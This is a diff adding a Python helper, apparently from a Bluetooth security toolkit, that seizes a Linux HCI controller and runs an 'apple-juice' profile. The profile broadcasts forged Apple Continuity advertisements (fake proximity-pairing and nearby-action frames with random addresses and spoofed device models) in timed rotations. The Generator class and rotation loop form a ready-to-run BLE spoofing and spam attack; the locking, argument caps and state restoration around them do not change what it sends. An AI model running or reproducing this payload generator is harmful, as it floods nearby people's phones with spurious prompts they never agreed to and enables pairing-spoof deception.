@@ -1,0 +1,691 @@
+#!/usr/bin/python3 -I
+# SPDX-License-Identifier: AGPL-3.0-only
+"""Bounded, allowlisted LE advertising over an exclusively owned HCI controller.
+
+The helper intentionally supports one profile and accepts no HCI opcodes or payload
+bytes from its caller.  The selected controller must already be powered off; this
+keeps BlueZ state out of the helper's ownership and lets HCI_CHANNEL_USER provide
+the kernel-enforced exclusive lease.  The helper additionally takes a process
+lease so a second invocation fails before touching the controller.
+"""
+from pathlib import Path
+import ctypes
+import errno
+import fcntl
+import hashlib
+import os
+import re
+import select
+import signal
+import socket
+import struct
+import sys
+import time
+
+ADAPTER = re.compile(r"hci[0-9]{1,3}")
+STABLE_ID = re.compile(r"[0-9a-f]{64}")
+PROFILE = "apple-juice"
+MAX_SECONDS = 60
+MAX_ROTATIONS = 120
+MIN_INTERVAL_MS = 250
+MAX_INTERVAL_MS = 30000
+HCI_COMMAND_TIMEOUT_SECONDS = 2.0
+ROTATION_COMMAND_COUNT = 5
+RELEASE_SETTLE_SECONDS = 5.0
+RESTORATION_STABLE_SECONDS = 3.0
+RESTORATION_TIMEOUT_SECONDS = 15.0
+RESTORATION_POLL_SECONDS = 0.25
+LOCK_ROOT = Path("/run/lock/marauder-bluetooth")
+
+AF_BLUETOOTH = getattr(socket, "AF_BLUETOOTH", 31)
+BTPROTO_HCI = getattr(socket, "BTPROTO_HCI", 1)
+HCI_CHANNEL_USER = 1
+HCI_CHANNEL_CONTROL = 3
+HCI_DEV_NONE = 0xffff
+HCI_DEV_MAX = 255
+SOCKADDR_HCI_SIZE = 6
+MGMT_OP_READ_INFO = 0x0004
+MGMT_OP_SET_POWERED = 0x0005
+MGMT_EV_CMD_COMPLETE = 0x0001
+MGMT_EV_CMD_STATUS = 0x0002
+MGMT_SETTING_POWERED = 1 << 0
+MGMT_READ_INFO_RESPONSE_SIZE = 280
+
+HCI_COMMAND_PKT = 0x01
+HCI_EVENT_PKT = 0x04
+EVT_CMD_COMPLETE = 0x0e
+EVT_CMD_STATUS = 0x0f
+LE_SET_RANDOM_ADDRESS = 0x2005
+LE_SET_ADVERTISING_PARAMETERS = 0x2006
+LE_SET_ADVERTISING_DATA = 0x2008
+LE_SET_ADVERTISE_ENABLE = 0x200a
+HCI_RESET = 0x0c03
+
+
+class SockaddrHci(ctypes.Structure):
+    """Native Linux ``struct sockaddr_hci`` from <bluetooth/hci.h>.
+
+    Linux defines all three fields as 16-bit native-endian values: sa_family_t,
+    unsigned short hci_dev, and unsigned short hci_channel.  Keeping the ABI
+    declaration here avoids Python's version-dependent AF_BLUETOOTH tuple
+    encoder, which cannot represent hci_channel on all supported releases.
+    """
+
+    _fields_ = (("hci_family", ctypes.c_ushort),
+                ("hci_dev", ctypes.c_ushort),
+                ("hci_channel", ctypes.c_ushort))
+
+
+if (ctypes.sizeof(SockaddrHci) != SOCKADDR_HCI_SIZE or
+        SockaddrHci.hci_family.offset != 0 or
+        SockaddrHci.hci_dev.offset != 2 or
+        SockaddrHci.hci_channel.offset != 4):
+    raise RuntimeError("Unsupported Linux sockaddr_hci ABI")
+
+_LIBC = ctypes.CDLL(None, use_errno=True)
+_LIBC_BIND = _LIBC.bind
+_LIBC_BIND.argtypes = (ctypes.c_int, ctypes.POINTER(SockaddrHci), ctypes.c_uint)
+_LIBC_BIND.restype = ctypes.c_int
+
+
+class SessionError(RuntimeError):
+    def __init__(self, phase, message):
+        super().__init__(message)
+        self.phase = phase
+
+
+def clean(value):
+    return "".join(c if 32 <= ord(c) < 127 else " " for c in str(value))[:96].strip()
+
+
+def emit(*fields):
+    print("\t".join(clean(field) for field in fields), flush=True)
+
+
+def text(path):
+    try:
+        return path.read_text().strip()
+    except OSError:
+        return ""
+
+
+def hardware_identity(node, physical):
+    for parent in (physical, *physical.parents):
+        if not (parent / "idVendor").exists():
+            continue
+        vendor = text(parent / "idVendor")
+        product = text(parent / "idProduct")
+        serial = text(parent / "serial")
+        interface = next((text(path / "bInterfaceNumber")
+                          for path in (physical, *physical.parents)
+                          if (path / "bInterfaceNumber").exists()), "")
+        location = serial if serial and serial.strip("0") else str(parent)
+        port = text(node / "device/port_number")
+        return "|".join((vendor, product, location, interface, port))
+    return str(physical)
+
+
+def adapter_stable_id(adapter, sys_class=Path("/sys/class")):
+    node = sys_class / "bluetooth" / adapter
+    if not node.exists():
+        raise SessionError("identity", "Selected Bluetooth adapter unavailable")
+    try:
+        physical = (node / "device").resolve(strict=True)
+    except OSError as error:
+        raise SessionError("identity", "Selected Bluetooth adapter identity unavailable") from error
+    identity = hardware_identity(node, physical)
+    return hashlib.sha256(("Bluetooth:" + identity).encode()).hexdigest()
+
+
+def resolve_adapter(stable_id, sys_class=Path("/sys/class")):
+    """Resolve one live MGMT index by physical identity, never by old hci name."""
+    matches = []
+    try:
+        adapters = sorted((sys_class / "bluetooth").iterdir(), key=lambda path: path.name)
+    except OSError:
+        return None
+    for node in adapters:
+        if not ADAPTER.fullmatch(node.name):
+            continue
+        try:
+            if adapter_stable_id(node.name, sys_class) == stable_id:
+                matches.append((node.name, int(node.name[3:])))
+        except SessionError:
+            continue
+    if len(matches) > 1:
+        raise SessionError("restore", "Bluetooth adapter identity resolved to multiple controllers")
+    return matches[0] if matches else None
+
+
+def canonical_unsigned(value, label, lower, upper):
+    if not value or (len(value) > 1 and value[0] == "0") or not value.isascii() or not value.isdigit():
+        raise SessionError("arguments", "Invalid " + label)
+    number = int(value)
+    if number < lower or number > upper:
+        raise SessionError("arguments", "Invalid " + label)
+    return number
+
+
+def validate_args(args, sys_class=Path("/sys/class")):
+    if len(args) != 7:
+        raise SessionError("arguments", "Profile, adapter, identity, seed, duration, rotations, and interval required")
+    profile, adapter, stable_id, seed, seconds, rotations, interval_ms = args
+    if profile != PROFILE:
+        raise SessionError("arguments", "Unsupported advertising profile")
+    if not ADAPTER.fullmatch(adapter) or not STABLE_ID.fullmatch(stable_id):
+        raise SessionError("arguments", "Invalid Bluetooth adapter identity")
+    request = {
+        "profile": profile,
+        "adapter": adapter,
+        "stable_id": stable_id,
+        "controller": canonical_unsigned(adapter[3:], "controller index", 0, 255),
+        "seed": canonical_unsigned(seed, "deterministic seed", 1, (1 << 64) - 1),
+        "seconds": canonical_unsigned(seconds, "duration", 1, MAX_SECONDS),
+        "rotations": canonical_unsigned(rotations, "rotation count", 1, MAX_ROTATIONS),
+        "interval_ms": canonical_unsigned(interval_ms, "rotation interval", MIN_INTERVAL_MS, MAX_INTERVAL_MS),
+    }
+    if adapter_stable_id(adapter, sys_class) != stable_id:
+        raise SessionError("identity", "Bluetooth adapter identity changed")
+    return request
+
+
+class ExclusiveLease:
+    def __init__(self, stable_id, root=None, owner_uid=0):
+        if root is None:
+            root = LOCK_ROOT
+        self.fd = -1
+        root_fd = -1
+        try:
+            root.mkdir(mode=0o755, parents=False, exist_ok=True)
+            root_flags = os.O_RDONLY | os.O_CLOEXEC | getattr(os, "O_DIRECTORY", 0)
+            root_flags |= getattr(os, "O_NOFOLLOW", 0)
+            root_fd = os.open(root, root_flags)
+            root_info = os.fstat(root_fd)
+            if ((root_info.st_mode & 0o170000) != 0o040000 or root_info.st_uid != owner_uid or
+                    root_info.st_mode & 0o022):
+                raise SessionError("ownership", "Unsafe Bluetooth controller lease directory")
+            flags = os.O_RDWR | os.O_CREAT | os.O_CLOEXEC | getattr(os, "O_NOFOLLOW", 0)
+            self.fd = os.open(stable_id + ".lock", flags, 0o600, dir_fd=root_fd)
+            info = os.fstat(self.fd)
+            if not stat_is_regular(info.st_mode) or info.st_uid != owner_uid or info.st_nlink != 1:
+                raise SessionError("ownership", "Unsafe Bluetooth controller lease")
+            fcntl.flock(self.fd, fcntl.LOCK_EX | fcntl.LOCK_NB)
+            os.ftruncate(self.fd, 0)
+            os.write(self.fd, (str(os.getpid()) + "\n").encode("ascii"))
+        except BlockingIOError as error:
+            self.close()
+            raise SessionError("ownership", "Bluetooth controller is already in use") from error
+        except SessionError:
+            self.close()
+            raise
+        except OSError as error:
+            self.close()
+            raise SessionError("ownership", "Unable to acquire Bluetooth controller lease") from error
+        finally:
+            if root_fd >= 0:
+                os.close(root_fd)
+
+    def close(self):
+        if self.fd >= 0:
+            try:
+                os.close(self.fd)
+            except OSError:
+                pass
+            self.fd = -1
+
+    def __enter__(self):
+        return self
+
+    def __exit__(self, *_unused):
+        self.close()
+
+
+def stat_is_regular(mode):
+    return (mode & 0o170000) == 0o100000
+
+
+class Generator:
+    ACTIONS = (0x27, 0x09, 0x02, 0x1e, 0x2b, 0x2f, 0x01, 0x06, 0x20)
+    DEVICES = (0x0220, 0x0f20, 0x1320, 0x1420, 0x0e20, 0x0a20, 0x0055, 0x0c20,
+               0x1120, 0x0520, 0x1020, 0x0920, 0x1720, 0x1220, 0x1620)
+    MASK = (1 << 64) - 1
+
+    def __init__(self, seed):
+        self.state = seed
+
+    def bounded(self, upper):
+        value = self.state
+        value ^= value >> 12
+        value ^= (value << 25) & self.MASK
+        value ^= value >> 27
+        self.state = value & self.MASK
+        return ((self.state * 0x2545f4914f6cdd1d) & self.MASK) % upper if upper else 0
+
+    def byte(self):
+        return self.bounded(255)
+
+    def next(self):
+        address = bytes((0x02, self.byte(), self.byte(), self.byte(), self.byte(), self.byte()))
+        if self.bounded(10) != 0:
+            payload = bytes((0x0a, 0xff, 0x4c, 0x00, 0x0f, 0x05, 0xc0,
+                             self.ACTIONS[self.bounded(len(self.ACTIONS))],
+                             self.byte(), self.byte(), self.byte()))
+        else:
+            model = self.DEVICES[self.bounded(len(self.DEVICES))]
+            payload = bytes((0x14, 0xff, 0x4c, 0x00, 0x07, 0x0f, 0x00,
+                             model >> 8, model & 0xff, 0xac, 0x90, 0x85, 0x75, 0x94, 0x65,
+                             self.byte(), self.byte(), self.byte(), self.byte(), self.byte(), 0x00))
+        return address, payload
+
+
+def address_text(address):
+    return ":".join(f"{value:02X}" for value in address)
+
+
+def rotation_commands(address, payload):
+    if len(address) != 6 or not payload or len(payload) > 31:
+        raise SessionError("protocol", "Invalid generated advertisement")
+    # HCI bdaddr_t is least-significant byte first. Generator addresses are in
+    # human-readable order and intentionally use the random NRPA address class.
+    random_address = bytes(reversed(address))
+    parameters = struct.pack("<HHBBB6sBB", 0x00a0, 0x00a0, 0x03, 0x01, 0x00,
+                             b"\x00" * 6, 0x07, 0x00)
+    advertisement = bytes((len(payload),)) + payload + bytes(31 - len(payload))
+    return ((LE_SET_ADVERTISE_ENABLE, b"\x00"),
+            (LE_SET_RANDOM_ADDRESS, random_address),
+            (LE_SET_ADVERTISING_PARAMETERS, parameters),
+            (LE_SET_ADVERTISING_DATA, advertisement),
+            (LE_SET_ADVERTISE_ENABLE, b"\x01"))
+
+
+def bind_hci_socket(sock, channel, controller, bind_call=_LIBC_BIND):
+    if channel == HCI_CHANNEL_CONTROL:
+        if controller != HCI_DEV_NONE:
+            raise ValueError("HCI control channel requires HCI_DEV_NONE")
+    elif channel == HCI_CHANNEL_USER:
+        if (not isinstance(controller, int) or isinstance(controller, bool) or
+                not 0 <= controller <= HCI_DEV_MAX):
+            raise ValueError("Invalid HCI user-channel controller")
+    else:
+        raise ValueError("Unsupported HCI channel")
+
+    address = SockaddrHci(AF_BLUETOOTH, controller, channel)
+    ctypes.set_errno(0)
+    if bind_call(sock.fileno(), ctypes.byref(address), ctypes.sizeof(address)) != 0:
+        error_number = ctypes.get_errno() or errno.EIO
+        raise OSError(error_number, os.strerror(error_number))
+
+
+def open_hci_socket(channel, controller, socket_factory=socket.socket, bind_call=_LIBC_BIND):
+    sock = None
+    try:
+        socket_type = socket.SOCK_RAW | getattr(socket, "SOCK_CLOEXEC", 0)
+        sock = socket_factory(AF_BLUETOOTH, socket_type, BTPROTO_HCI)
+        os.set_inheritable(sock.fileno(), False)
+        bind_hci_socket(sock, channel, controller, bind_call)
+        return sock
+    except (OSError, ValueError) as error:
+        if sock is not None:
+            try:
+                sock.close()
+            except OSError:
+                pass
+        raise SessionError("ownership", "Unable to take exclusive HCI controller ownership") from error
+
+
+def mgmt_read_info(sock, controller, timeout=2.0):
+    try:
+        sock.sendall(struct.pack("<HHH", MGMT_OP_READ_INFO, controller, 0))
+        deadline = time.monotonic() + timeout
+        while True:
+            remaining = deadline - time.monotonic()
+            if remaining <= 0:
+                raise SessionError("state", "Bluetooth controller state query timed out")
+            readable, _, _ = select.select((sock,), (), (), remaining)
+            if not readable:
+                continue
+            packet = sock.recv(1024)
+            if len(packet) < 6:
+                raise SessionError("state", "Malformed Bluetooth controller state response")
+            event, index, length = struct.unpack_from("<HHH", packet)
+            if length != len(packet) - 6:
+                raise SessionError("state", "Malformed Bluetooth controller state response")
+            if index != controller:
+                continue
+            body = packet[6:]
+            if event == MGMT_EV_CMD_STATUS:
+                if len(body) != 3:
+                    raise SessionError("state", "Malformed Bluetooth controller status response")
+                opcode, status = struct.unpack_from("<HB", body)
+                if opcode == MGMT_OP_READ_INFO:
+                    raise SessionError("state", f"Bluetooth controller state rejected ({status})")
+                continue
+            if event != MGMT_EV_CMD_COMPLETE:
+                continue
+            if len(body) < 3:
+                raise SessionError("state", "Malformed Bluetooth controller completion response")
+            opcode, status = struct.unpack_from("<HB", body)
+            if opcode != MGMT_OP_READ_INFO:
+                continue
+            response = body[3:]
+            if status:
+                raise SessionError("state", f"Bluetooth controller state unavailable ({status})")
+            if len(response) != MGMT_READ_INFO_RESPONSE_SIZE:
+                raise SessionError("state", "Malformed Bluetooth controller information response")
+            return struct.unpack_from("<I", response, 13)[0]
+    except SessionError:
+        raise
+    except OSError as error:
+        raise SessionError("state", "Bluetooth controller state query failed") from error
+
+
+def mgmt_set_powered(sock, controller, powered, timeout=2.0):
+    """Apply the sole allowlisted MGMT mutation and return current settings."""
+    try:
+        parameters = bytes((1 if powered else 0,))
+        sock.sendall(struct.pack("<HHH", MGMT_OP_SET_POWERED, controller, len(parameters)) + parameters)
+        deadline = time.monotonic() + timeout
+        while True:
+            remaining = deadline - time.monotonic()
+            if remaining <= 0:
+                raise SessionError("restore", "Bluetooth controller power restoration timed out")
+            readable, _, _ = select.select((sock,), (), (), remaining)
+            if not readable:
+                continue
+            packet = sock.recv(1024)
+            if len(packet) < 6:
+                raise SessionError("restore", "Malformed Bluetooth power response")
+            event, index, length = struct.unpack_from("<HHH", packet)
+            if length != len(packet) - 6:
+                raise SessionError("restore", "Malformed Bluetooth power response")
+            if index != controller:
+                continue
+            body = packet[6:]
+            if event == MGMT_EV_CMD_STATUS:
+                if len(body) != 3:
+                    raise SessionError("restore", "Malformed Bluetooth power status response")
+                opcode, status = struct.unpack_from("<HB", body)
+                if opcode == MGMT_OP_SET_POWERED:
+                    raise SessionError("restore", f"Bluetooth controller power restoration rejected ({status})")
+                continue
+            if event != MGMT_EV_CMD_COMPLETE or len(body) < 3:
+                continue
+            opcode, status = struct.unpack_from("<HB", body)
+            if opcode != MGMT_OP_SET_POWERED:
+                continue
+            response = body[3:]
+            if status:
+                raise SessionError("restore", f"Bluetooth controller power restoration failed ({status})")
+            if len(response) != 4:
+                raise SessionError("restore", "Malformed Bluetooth power completion response")
+            return struct.unpack("<I", response)[0]
+    except SessionError:
+        raise
+    except OSError as error:
+        raise SessionError("restore", "Bluetooth controller power restoration failed") from error
+
+
+def ensure_dedicated_off(settings):
+    if settings & MGMT_SETTING_POWERED:
+        raise SessionError("state", "Dedicated controller must be powered off before raw HCI use")
+
+
+def drop_privileges():
+    try:
+        os.setgroups([])
+        os.setgid(65534)
+        os.setuid(65534)
+    except OSError as error:
+        raise SessionError("privilege", "Unable to drop helper privileges") from error
+    if os.getuid() != 65534 or os.geteuid() != 65534 or os.getgid() != 65534 or os.getegid() != 65534:
+        raise SessionError("privilege", "Helper privilege drop was incomplete")
+
+
+class HciTransport:
+    def __init__(self, sock):
+        self.sock = sock
+
+    def command(self, opcode, parameters, timeout=HCI_COMMAND_TIMEOUT_SECONDS):
+        packet = bytes((HCI_COMMAND_PKT,)) + struct.pack("<HB", opcode, len(parameters)) + parameters
+        try:
+            self.sock.sendall(packet)
+            deadline = time.monotonic() + timeout
+            while True:
+                remaining = deadline - time.monotonic()
+                if remaining <= 0:
+                    raise SessionError("hci", f"HCI command 0x{opcode:04X} timed out")
+                readable, _, _ = select.select((self.sock,), (), (), remaining)
+                if not readable:
+                    continue
+                event = self.sock.recv(260)
+                if len(event) < 3 or event[0] != HCI_EVENT_PKT or event[2] != len(event) - 3:
+                    raise SessionError("hci", f"Malformed HCI response for command 0x{opcode:04X}")
+                if event[1] not in (EVT_CMD_COMPLETE, EVT_CMD_STATUS):
+                    continue
+                if len(event) != 7 or event[2] != 4:
+                    raise SessionError("hci", f"Malformed HCI response for command 0x{opcode:04X}")
+                if event[1] == EVT_CMD_COMPLETE:
+                    completed = struct.unpack_from("<H", event, 4)[0]
+                    if completed != opcode:
+                        continue
+                    status = event[6]
+                    if status:
+                        raise SessionError("hci", f"HCI command 0x{opcode:04X} failed ({status})")
+                    return
+                if event[1] == EVT_CMD_STATUS:
+                    status, completed = event[3], struct.unpack_from("<H", event, 5)[0]
+                    if completed != opcode:
+                        continue
+                    if status:
+                        raise SessionError("hci", f"HCI command 0x{opcode:04X} failed ({status})")
+        except SessionError:
+            raise
+        except OSError as error:
+            raise SessionError("hci", f"HCI command 0x{opcode:04X} transport failed") from error
+
+
+class Cancellation:
+    def __init__(self, stdin=sys.stdin.buffer):
+        self.stdin = stdin
+        self.requested = False
+
+    def stop(self, *_unused):
+        self.requested = True
+
+    def wait(self, seconds):
+        if self.requested:
+            return True
+        try:
+            readable, _, _ = select.select((self.stdin,), (), (), max(0.0, seconds))
+            if readable:
+                data = os.read(self.stdin.fileno(), 1)
+                if not data:
+                    self.requested = True
+        except (OSError, ValueError):
+            self.requested = True
+        return self.requested
+
+
+def run_rotations(request, transport, cancelled, identity_ok, monotonic=time.monotonic,
+                  sleeper=None, progress=emit):
+    generator = Generator(request["seed"])
+    deadline = monotonic() + request["seconds"]
+    dwell = request["interval_ms"] / 1000.0
+    # A rotation that starts must be able to complete all bounded HCI commands
+    # and its full advertised dwell before the helper's safety deadline. This
+    # keeps count/dwell authoritative instead of silently shortening rotation 30.
+    rotation_budget = ROTATION_COMMAND_COUNT * HCI_COMMAND_TIMEOUT_SECONDS + dwell
+    completed = 0
+    for index in range(1, request["rotations"] + 1):
+        if cancelled.wait(0) or monotonic() + rotation_budget > deadline:
+            break
+        if not identity_ok():
+            raise SessionError("identity", "Bluetooth adapter identity changed")
+        address, payload = generator.next()
+        for opcode, parameters in rotation_commands(address, payload):
+            if cancelled.wait(0):
+                break
+            transport.command(opcode, parameters)
+        if cancelled.requested:
+            break
+        completed = index
+        progress("progress", index, request["rotations"], address_text(address), payload.hex().upper())
+        if sleeper is not None:
+            sleeper(dwell)
+        elif cancelled.wait(dwell):
+            break
+    return completed
+
+
+def cleanup(transport):
+    failures = []
+    if transport is not None:
+        for opcode, parameters in ((LE_SET_ADVERTISE_ENABLE, b"\x00"), (HCI_RESET, b"")):
+            try:
+                transport.command(opcode, parameters)
+            except Exception as error:
+                failures.append(clean(error))
+    if failures:
+        raise SessionError("restore", "; ".join(failures))
+
+
+def restore_controller(control, stable_id, initial_settings,
+                       resolver=resolve_adapter, read_info=mgmt_read_info,
+                       set_powered=mgmt_set_powered, monotonic=time.monotonic,
+                       sleeper=time.sleep, settle_seconds=RELEASE_SETTLE_SECONDS,
+                       stable_seconds=RESTORATION_STABLE_SECONDS,
+                       timeout_seconds=RESTORATION_TIMEOUT_SECONDS,
+                       poll_seconds=RESTORATION_POLL_SECONDS):
+    """Wait through reattach, restore power, then prove settings stay stable."""
+    started = monotonic()
+    settle_deadline = started + settle_seconds
+    deadline = started + timeout_seconds
+    stable_since = None
+    stable_controller = None
+    last_failure = "Bluetooth adapter did not reattach"
+    unrelated_mask = 0xffffffff ^ MGMT_SETTING_POWERED
+
+    while monotonic() <= deadline:
+        try:
+            resolved = resolver(stable_id)
+        except SessionError:
+            raise
+        except Exception as error:
+            last_failure = clean(error) or "Bluetooth adapter identity resolution failed"
+            resolved = None
+        if resolved is None:
+            stable_since = None
+            stable_controller = None
+        else:
+            _adapter, controller = resolved
+            try:
+                current_settings = read_info(control, controller)
+                last_failure = "Bluetooth controller settings were not restored"
+            except Exception as error:
+                last_failure = clean(error) or "Bluetooth controller state query failed"
+                current_settings = None
+                stable_since = None
+                stable_controller = None
+
+            now = monotonic()
+            if current_settings is not None and now >= settle_deadline:
+                if ((current_settings ^ initial_settings) & unrelated_mask) != 0:
+                    raise SessionError("restore",
+                                       "Bluetooth controller unrelated settings were not restored")
+                if (current_settings ^ initial_settings) & MGMT_SETTING_POWERED:
+                    set_powered(control, controller, bool(initial_settings & MGMT_SETTING_POWERED))
+                    stable_since = None
+                    stable_controller = None
+                else:
+                    if stable_controller != controller:
+                        stable_controller = controller
+                        stable_since = now
+                    elif stable_since is not None and now - stable_since >= stable_seconds:
+                        return controller
+        remaining = deadline - monotonic()
+        if remaining <= 0:
+            break
+        sleeper(min(poll_seconds, remaining))
+    raise SessionError("restore", last_failure + " within the bounded verification window")
+
+
+def close_socket(sock):
+    if sock is not None:
+        try:
+            sock.close()
+        except OSError as error:
+            return SessionError("restore", clean(error) or "Bluetooth socket close failed")
+    return None
+
+
+def main(args):
+    request = None
+    lease = None
+    cancellation = Cancellation()
+    for caught in (signal.SIGINT, signal.SIGTERM, signal.SIGHUP, signal.SIGQUIT):
+        signal.signal(caught, cancellation.stop)
+    control = user = None
+    transport = None
+    initial_settings = None
+    user_channel_taken = False
+    completed = 0
+    primary_error = None
+    restoration_error = None
+    try:
+        request = validate_args(args)
+        emit("status", "Acquiring")
+        lease = ExclusiveLease(request["stable_id"])
+        if adapter_stable_id(request["adapter"]) != request["stable_id"]:
+            raise SessionError("identity", "Bluetooth adapter identity changed")
+        control = open_hci_socket(HCI_CHANNEL_CONTROL, HCI_DEV_NONE)
+        initial_settings = mgmt_read_info(control, request["controller"])
+        ensure_dedicated_off(initial_settings)
+        user = open_hci_socket(HCI_CHANNEL_USER, request["controller"])
+        user_channel_taken = True
+        if adapter_stable_id(request["adapter"]) != request["stable_id"]:
+            raise SessionError("identity", "Bluetooth adapter identity changed")
+        transport = HciTransport(user)
+        drop_privileges()
+        identity_ok = lambda: adapter_stable_id(request["adapter"]) == request["stable_id"]
+        emit("status", "Ready")
+        completed = run_rotations(request, transport, cancellation, identity_ok)
+    except SessionError as error:
+        primary_error = error
+    except Exception as error:
+        primary_error = SessionError("internal", clean(error) or "Unexpected helper failure")
+    finally:
+        if user_channel_taken:
+            emit("status", "Restoring")
+            try:
+                cleanup(transport)
+            except SessionError as error:
+                restoration_error = error
+            restoration_error = restoration_error or close_socket(user)
+            user = None
+            try:
+                restore_controller(control, request["stable_id"], initial_settings)
+            except SessionError as error:
+                restoration_error = restoration_error or error
+        else:
+            close_error = close_socket(user)
+            restoration_error = restoration_error or close_error
+        control_error = close_socket(control)
+        if user_channel_taken:
+            restoration_error = restoration_error or control_error
+        if lease is not None:
+            lease.close()
+    if restoration_error is not None:
+        message = clean(restoration_error)
+        if primary_error is not None:
+            message = clean(primary_error) + "; restoration: " + message
+        emit("error", "restore", "failed", message)
+        return 1
+    if primary_error is not None:
+        emit("error", primary_error.phase, "restored", primary_error)
+        return 1
+    emit("done", completed, "restored")
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main(sys.argv[1:]))
